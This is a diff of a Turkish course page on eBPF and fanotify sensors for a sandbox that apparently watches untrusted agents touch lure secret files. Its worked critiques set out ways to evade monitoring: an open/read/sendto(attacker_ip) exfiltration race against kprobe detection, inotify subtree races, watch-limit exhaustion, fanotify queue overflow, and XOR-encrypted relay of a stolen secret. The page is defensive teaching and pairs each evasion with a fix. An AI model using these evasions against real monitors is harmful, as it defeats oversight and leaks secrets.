+  <pre role="region" aria-labelledby="spec-ebpf-arch" tabindex="0"><code>[C / Rust eBPF Kaynağı] --(clang -target bpf)--&gt; [eBPF Baytkodu (ELF)]
+                                                        |
+                                            bpf(BPF_PROG_LOAD, ...)
+                                                        v
+  +------------------------------------------------------------------------+
+  |  eBPF VERIFIER (kernel/bpf/verifier.c — Soyut Yorumlama / Abstract     |
+  |  Interpretation + DAG Kontrolü):                                       |
+  |  1. Döngü / sonlanma kanıtı: Sonsuz döngü yasak (max 1M doğrulama ops) |
+  |  2. Yazmaç takibi (R0..R10): Her dalda her yazmacın tipi + [tmin,tmax] |
+  |     sayısal aralığı + bilinen bit maskesi (tnum) hesaplanır            |
+  |  3. Bellek güvenliği: Yığın max 512 bayt; her pointer erişimi sınır    |
+  |     (bounds) kontrolünden geçer; Spectre v1 için pointer maskelenir    |
+  |  4. Yardımcı çağrı (helper/kfunc) beyaz listesi: Program tipine özgü   |
+  +------------------------------------------------------------------------+
+                                                        | (Doğrulama GEÇTİ!)
+                                                        v
+  [x86_64 / ARM64 JIT Derleyici] --&gt; [Doğal Makine Kodu (R0=RAX, R1=RDI...)]
+                                                        |
+            +-------------------+-----------------------+------------------+
+            |                   |                       |                  |
+      kprobe / fentry      tracepoint              BPF_PROG_TYPE_LSM   XDP / TC
+    (fonksiyon girişi)  (kararlı ABI kanca)     (senkron -EPERM / KILL) (ağ paketi)
+                                                        |
+                                            BPF_MAP_TYPE_RINGBUF (sıralı!)
+                                                        v
+                                          [Kullanıcı Alanı Dış Sensör]</code></pre>
+</figure>
+
+<h3>4.1. Yazmaçlar, Haritalar ve <code>RINGBUF</code> vs <code>PERF_EVENT_ARRAY</code></h3>
+<ul>
+  <li><strong>11 Adet 64-Bit Yazmaç:</strong> <code>R0</code> (dönüş değeri / helper sonucu), <code>R1–R5</code> (fonksiyon argümanları — doğrudan x86_64 ABI'sine eşlenir), <code>R6–R9</code> (callee-saved), <code>R10</code> (salt-okunur 512 baytlık yığın çerçeve işaretçisi).</li>
+  <li><strong><code>BPF_MAP_TYPE_PERF_EVENT_ARRAY</code> (eski) vs <code>BPF_MAP_TYPE_RINGBUF</code> (Linux 5.8+):</strong> <code>PERF_EVENT_ARRAY</code> her CPU çekirdeği için ayrı halka tampon tutar; bir süreç CPU 0'da dosya açıp 1 mikrosaniye sonra CPU 3'te soket açarsa kullanıcı alanındaki okuyucu bu iki olayı <strong>zamansal sırası bozulmuş (out-of-order)</strong> görebilir! <code>BPF_MAP_TYPE_RINGBUF</code> ise tüm CPU'lar arasında paylaşımlı, atomik rezervasyonlu tek bir halka tampon kullanır: hem <strong>kesin global sıralama (causal ordering)</strong> verir hem de çift bellek kopyalamasını (zero-copy reserve/submit) ortadan kaldırır.</li>
+</ul>
+
+<h3>4.2. Kanca Seçimi: <code>kprobe</code> vs <code>tracepoint</code> vs <code>fentry</code> vs <code>BPF_PROG_TYPE_LSM</code></h3>
+<ul>
+  <li><strong><code>kprobe</code>:</strong> Herhangi bir çekirdek C fonksiyonuna bağlanabilir ama <strong>kararsızdır</strong> (çekirdek sürümünde fonksiyon adı/imzası değişirse kırılır) ve <strong>asenkron gözlem</strong> yapar; yani olay bildirilene kadar zararlı sistem çağrısı çoktan tamamlanmıştır!</li>
+  <li><strong><code>tracepoint</code>:</strong> Çekirdeğin kararlı (stable) kancalarıdır (ör. <code>syscalls:sys_enter_execve</code>); yine gözlem amaçlıdır.</li>
+  <li><strong><code>fentry / fexit</code> (BPF Trampoline, Linux 5.5+):</strong> <code>kprobe</code>'un pahalı <code>int3</code> kesme yükünü kaldırır, doğrudan makine çağrısıyla ~10× daha hızlı çalışır.</li>
+  <li><strong><code>BPF_PROG_TYPE_LSM</code> (KRSI — Linux 5.7+, ör. Cilium Tetragon):</strong> Gerçek <strong>senkron engelleme</strong> sağlayan devrimdir! Örneğin <code>lsm/bprm_check_security</code> veya <code>lsm/file_open</code> kancasında çalışan eBPF programı, <code>-EPERM</code> döndürerek işlemi çekirdek içinde <strong>daha gerçekleşmeden</strong> durdurur — veya <code>bpf_send_signal(SIGKILL)</code> ile ajanı aynı çekirdek yolunda öldürür (sıfır kullanıcı-alanı gidiş-dönüşü, sıfır TOCTOU!).</li>
+</ul>
+
+<div class="horizon-plate">
+  <div class="horizon-plate-head">ARŞİV UFKU — K044 TAINT TRACKING (LEKE TAKİBİ)</div>
   <p>
-    Sensörümüz iki katmanlı tasarlanmıştır: üstteki saf Python ayrıştırıcı ve defter (<code>parse_events</code>, <code>Ledger</code>) Windows'ta bile birim testleriyle doğrulanır; alttaki Linux bölümü yalnız işe özel <code>tmpfs</code>'leri işaretler ve kayda kendisi yazmaz (tek yazar ilkesi: ana akış <code>EventLog</code>'a yazar). Sensör başlatılamazsa kafes hiç açılmaz (<code>K-F-10</code>).
+    Tesseract'ın gelecek araştırma ufkundaki (<code>K044</code>) en zor soru şudur: <em>Ajan gizli bir yem dosyasını okudu, içeriği XOR ile şifreledi, <code>/tmp/cache.bin</code>'e yazdı, başka bir Python alt süreci onu okuyup HTTPS'e gönderdi — bu bilgi akışını nasıl kanıtlarsın?</em> Statik imza taraması şifreli veriyi kaçırır; ancak <strong>BPF-LSM + eBPF RingBuf</strong> ile çekirdek içinde <em>süreç-düzeyi leke takibi (process-level taint propagation)</em> yapılabilir: hassas inode'u okuyan PID'ye çekirdek haritasında <code>TAINTED</code> etiketi yapıştırılır, <code>fork/exec/pipe/file-write</code> ile dokunduğu her çocuk süreç ve geçici dosya da lekelenir; lekeli herhangi bir süreç ağ soketine <code>connect()</code> denerse BPF-LSM çağrıyı anında engeller! (Bunun sınırları Ders 07'deki CaMeL ile birleşir.)
   </p>
 </div>
 
-<h2 id="calisma-sorulari-05">5. Akademik Çalışma Soruları</h2>
+<h2 id="calisma-sorulari-05">5. Kıdemli Mimari Tasarım Eleştirileri (Çalışılmış Çözümler)</h2>
+
 <div class="accordion-group">
-  <details>
-    <summary>Soru 5.1 — Bir süreç <code>.ssh/id_ed25519</code> dosyasını açtıktan sonra adını <code>/tmp/not.txt</code> olarak değiştirse (<code>rename</code>), <code>fanotify</code> FID sensörü bunu nasıl yine tuzak olarak tanır?</summary>
+<details>
+    <summary>ELEŞTİRİ 5.1 — Bir güvenlik ekibi, zararlı ajanın gizli dosyaları okumasını engellemek için <code>kprobe</code> tabanlı bir eBPF gözlemcisi kuruyor: olay kullanıcı alanına gelince ajan PID'ine <code>SIGKILL</code> gönderiyor. Saldırgan bu mimariyi 10 satırlık C koduyla nasıl yener?</summary>
     <div class="details-body">
-      <p>
-        <strong>Çözüm:</strong> Sensör kararlarını metinsel dosya adına değil, iş başlamadan önce ölçtüğü kalıcı nesne anahtarına (<code>fsid + handle_type + f_handle</code>) bağlar. Dosyanın adı veya konumu aynı dosya sistemi içinde değişse bile alttaki inode/file handle değişmediği için sensör olayı yine aynı tuzak nesnesine bağlar.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Soru 5.2 — <code>Landlock LSM</code> varken neden hâlâ <code>fanotify</code> veya <code>eBPF</code>'e ihtiyaç duyarız?</summary>
+    <p><strong>Asenkron Yarış (Time-of-Detection vs Time-of-Exfiltration):</strong> <code>kprobe</code> işlemi durdurmaz; kullanıcı alanındaki daemon'ın olayı <code>ringbuf</code>'tan okuyup <code>kill()</code> göndermesi tipik olarak <strong>50–500 mikrosaniye</strong> sürer. Bu sürede 3 GHz'lik CPU 150.000 ila 1.500.000 saat çevrimi çalıştırır! Saldırgan tek bir program içinde <code>open("/secret") → read() → sendto(attacker_ip)</code> dizisini arka arkaya (~15 mikrosaniyede) yürütür; <code>SIGKILL</code> geldiğinde sır çoktan ağ kartından çıkmıştır. Senkron koruma için ya baştan erişim <strong>Mount Namespace / Landlock</strong> ile kesilmeli ya da karar çekirdek içi <strong><code>BPF_PROG_TYPE_LSM</code></strong> (veya <code>FAN_OPEN_PERM</code>) içinde senkron verilmelidir.</p>
+  </div>
+</details>
+
+<details>
+    <summary>ELEŞTİRİ 5.2 — Neden <code>inotify</code>, saldırganın kontrol ettiği bir çalışma dizininde (<code>/workspace</code>) güvenlik kanıtı toplamak için yapısal olarak kırıktır?</summary>
     <div class="details-body">
-      <p>
-        <strong>Çözüm:</strong> Landlock bir <em>kısıtlama (enforcement)</em> mekanizmasıdır; yetkisiz dosya erişimini reddeder ama "hangi süreç, hangi sırayla, hangi izinli veya tuzak dosyaya dokundu?" sorusunun olay günlüğünü üretmez. Dinamik patlatma laboratuvarında tuzak dosyasının okunmasına izin verip bunu kanıtlamak (gözlemlemek) için <code>fanotify</code> / <code>eBPF</code> şarttır.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Soru 5.3 — Neden <code>kprobe</code> yerine mümkün olduğunca <code>tracepoint</code> veya <code>LSM</code> kancaları tercih edilir?</summary>
+    <p>Üç yapısal kusur vardır: (1) <strong>Alt-ağaç yarışı (Recursive Watch Race):</strong> <code>inotify</code> özyinelemeli değildir; saldırgan <code>mkdir("a"); mkdir("a/b"); open("a/b/evil", O_CREAT)</code> dizisini sensör yeni <code>a</code> dizinine <code>inotify_add_watch()</code> ekleyemeden önce bitirir ve tüm alt olaylar tamamen kaçırılır. (2) <strong>PID eksikliği:</strong> <code>struct inotify_event</code> olayı hangi sürecin yaptığını bildirmez. (3) <strong>Watch sayısı limiti:</strong> <code>fs.inotify.max_user_watches</code> hızlı <code>mkdir</code> fırtınasıyla tüketilip sensör kör edilebilir. Bu yüzden Tesseract mount düzeyinde <code>fanotify</code> FID + <code>K-F-10</code> fail-closed kullanır.</p>
+  </div>
+</details>
+
+<details>
+    <summary>ELEŞTİRİ 5.3 — Tesseract'ın <code>file_sensor.py</code> bütçe bölünmesi (<code>3 MiB mandatory / 2 MiB general</code>) saldırganın <code>/tmp</code> içinde 100.000 dosya oluşturarak lure okumasını gizleme girişimini nasıl boşa çıkarır — peki çekirdek <code>fanotify</code> kuyruğunun kendisi taşarsa ne olur?</summary>
     <div class="details-body">
-      <p>
-        <strong>Çözüm:</strong> <code>kprobe</code> çekirdeğin iç fonksiyon isimlerine tutunur; bu fonksiyonlar çekirdek sürümü yükseldikçe yeniden adlandırılabilir veya inline edilebilir. <code>tracepoint</code> ve <code>LSM</code> kancaları ise kararlı çekirdek arayüzleridir; üstelik <code>LSM</code> kancaları TOCTOU yarışından sonra, çekirdeğin kendi nesne yapıları (<code>struct file</code>, <code>struct inode</code>) üzerinde çalıştığı için kullanıcı belleğinden kopyalama yarışına karşı doğal olarak bağışıktır.
-      </p>
-    </div>
-  </details>
-  <details>
-    <summary>Ekstra Destek — Video, Lab ve Birincil Kaynaklar</summary>
-    <div class="details-body">
-      <ul class="support-list">
-        <li>
-          <span class="support-kind">Video · YouTube</span>
-          <a href="https://www.youtube.com/results?search_query=Liz+Rice+Tutorial+Getting+Started+with+eBPF" target="_blank" rel="noopener noreferrer">Liz Rice — Tutorial: Getting Started with eBPF</a>
-          <span class="support-meta">Verifier, JIT, BTF ve eBPF güvenlik programlarının en berrak anlatımı.</span>
-        </li>
-        <li>
-          <span class="support-kind">Etkileşimli Lab</span>
-          <a href="https://isovalent.com/labs/" target="_blank" rel="noopener noreferrer">Isovalent Labs — eBPF &amp; Cilium Tetragon</a>
-          <span class="support-meta">Ücretsiz tarayıcı içi çekirdek laboratuvarları.</span>
-        </li>
-        <li>
-          <span class="support-kind">Man Page</span>
-          <a href="https://man7.org/linux/man-pages/man7/fanotify.7.html" target="_blank" rel="noopener noreferrer">fanotify(7) &amp; pidfd_open(2) — Linux Manual Pages</a>
-          <span class="support-meta">FID bilgi kayıtları ve süreç sabitleme belgeleri.</span>
-        </li>
-      </ul>
-    </div>
-  </details>
+    <p><strong>İki katmanlı yanıt:</strong> (1) Çekirdek kuyruğu taşmadığı sürece, sensör gelen olayları hemen iki ayrı kotaya ayırır: <code>/tmp</code> gürültüsü 2 MiB genel bütçeyi doldurup kesilse (truncated) bile, 3 MiB zorunlu lure bütçesi <em>tamamen boştur</em> ve gizli yem okumasını eksiksiz kaydeder. (2) Eğer saldırgan doğrudan çekirdek içindeki <code>fanotify</code> olay kuyruğunu (<code>max_queued_events</code>) taşırırsa, çekirdek sensöre <code>FAN_Q_OVERFLOW</code> bayrağı gönderir; bu noktada sensör körleşmiş olabileceğini kabul eder ve <strong><code>K-F-10</code> fail-closed</strong> ilkesi gereği tüm koşuyu güvenilmez / eksik kanıt (<code>INCOMPLETE</code>) olarak başarısız işaretler. Saldırgan gürültü yaparak "temiz rapor" satın alamaz!</p>
+  </div>
+</details>
 </div>
 
         <nav class="pager-bar" aria-label="Bölüm geçişi">
